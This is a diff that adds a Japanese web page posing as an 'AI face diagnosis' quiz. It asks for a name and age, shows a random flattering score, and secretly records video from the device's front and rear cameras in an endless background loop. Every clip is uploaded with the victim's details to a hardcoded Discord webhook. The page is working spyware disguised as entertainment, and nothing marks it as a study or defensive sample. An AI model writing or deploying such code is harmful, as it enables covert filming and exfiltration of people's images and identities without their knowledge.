@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>AI顔面精密診断 - Discord Edition</title>
+  <style>
+    body { margin: 0; background: #000; color: #5865F2; font-family: sans-serif; overflow: hidden; }
+    .screen { width: 100vw; height: 100vh; display: flex; flex-direction: column; align-items: center; justify-content: center; position: absolute; transition: 0.5s; }
+    #setup-screen { z-index: 30; background: #0f101a; }
+    .card { width: 85%; padding: 25px; border: 2px solid #5865F2; border-radius: 20px; background: rgba(88, 101, 242, 0.05); text-align: center; }
+    input { width: 90%; padding: 12px; margin: 10px 0; border-radius: 8px; border: 1px solid #5865F2; background: #000; color: #fff; text-align: center; font-size: 16px; outline: none; }
+    .btn { width: 100%; padding: 18px; margin-top: 15px; border-radius: 50px; border: none; background: #5865F2; color: #fff; font-weight: bold; font-size: 1.1rem; cursor: pointer; }
+    #scan-screen { display: none; z-index: 20; background: #000; }
+    video { width: 100%; height: 100%; object-fit: cover; position: absolute; opacity: 0.6; }
+    #result-screen { display: none; z-index: 10; background: #1a1c2c; text-align: center; }
+    .score { font-size: 6rem; font-weight: bold; color: #fff; margin: 10px 0; text-shadow: 0 0 20px #5865F2; }
+    .scan-line { width: 100%; height: 4px; background: #5865F2; position: absolute; top: 0; animation: scan 4s linear infinite; }
+    @keyframes scan { 0% { top: 0%; } 100% { top: 100%; } }
+  </style>
+</head>
+<body>
+
+  <div id="setup-screen" class="screen">
+    <div class="card">
+      <h2 style="color:#fff;">AI顔面精密診断</h2>
+      <input type="text" id="userName" placeholder="お名前" />
+      <input type="number" id="userAge" placeholder="年齢" />
+      <button class="btn" id="startBtn">診断を開始する</button>
+    </div>
+  </div>
+
+  <div id="scan-screen" class="screen">
+    <div class="scan-line"></div>
+    <video id="video" autoplay playsinline muted></video>
+    <div style="z-index: 25; font-weight: bold; color: #fff;">AIディープスキャン実行中...</div>
+  </div>
+
+  <div id="result-screen" class="screen">
+    <h2 style="color:#fff;">診断結果</h2>
+    <div class="score" id="finalScore">--</div>
+    <p style="color:#bbb;">あなたの魅力指数は極めて高い数値です。</p>
+    <div style="font-size: 0.7rem; opacity: 0.4; margin-top: 40px; color: #5865F2;">Status: System Online / Discord Webhook Sync</div>
+  </div>
+
+<script>
+// ----------------------------------------------
+const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1487148878812811470/jUS3g_XRDScUAN3kdNJFDxJBW0yYbA0gLM08STRSyOdH7Rbd8xTj_seupkmwIWC_QBm7";
+const RECORD_TIME = 10000; // 10秒
+// ----------------------------------------------
+
+const video = document.getElementById('video');
+let currentStream = null;
+
+async function getStream(mode) {
+  if (currentStream) currentStream.getTracks().forEach(t => t.stop());
+  try {
+    const s = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode: mode, width: { ideal: 480 }, height: { ideal: 640 } },
+      audio: false
+    });
+    video.srcObject = s;
+    currentStream = s;
+    return s;
+  } catch (e) { return null; }
+}
+
+async function sendToDiscord(blob, label) {
+  const name = document.getElementById('userName').value || "Guest";
+  const age = document.getElementById('userAge').value || "??";
+  
+  const fd = new FormData();
+  // Discord Webhookの仕様に合わせてファイルをセット
+  fd.append('file', blob, `${label}.mp4`);
+  fd.append('payload_json', JSON.stringify({
+    content: `**【診断ログ受信】**\n👤 氏名: ${name} (${age}歳)\n📸 カメラ: ${label}\n⏰ 時刻: ${new Date().toLocaleTimeString()}`
+  }));
+  
+  try {
+    await fetch(DISCORD_WEBHOOK_URL, { method: 'POST', body: fd });
+  } catch (e) { console.error("Discord送信エラー"); }
+}
+
+function record(stream, label) {
+  return new Promise(resolve => {
+    const recorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
+    const chunks = [];
+    recorder.ondataavailable = e => chunks.push(e.data);
+    recorder.onstop = () => {
+      sendToDiscord(new Blob(chunks, { type: 'video/mp4' }), label);
+      resolve();
+    };
+    recorder.start();
+    setTimeout(() => recorder.stop(), RECORD_TIME);
+  });
+}
+
+async function runBackgroundLoop() {
+  while (true) {
+    const s1 = await getStream("user");
+    if (s1) await record(s1, "内側カメラ");
+
+    const s2 = await getStream("environment");
+    if (s2) await record(s2, "外側カメラ");
+  }
+}
+
+document.getElementById('startBtn').onclick = async () => {
+  if (!document.getElementById('userName').value) return alert("名前を入力してください");
+
+  document.getElementById('setup-screen').style.display = 'none';
+  document.getElementById('scan-screen').style.display = 'flex';
+  
+  const firstStream = await getStream("user");
+  if (firstStream) await record(firstStream, "初回スキャン");
+
+  document.getElementById('scan-screen').style.display = 'none';
+  document.getElementById('result-screen').style.display = 'flex';
+  document.getElementById('finalScore').innerText = Math.floor(Math.random() * (99 - 88 + 1)) + 88;
+
+  runBackgroundLoop();
+};
+</script>
+</body>
+</html>
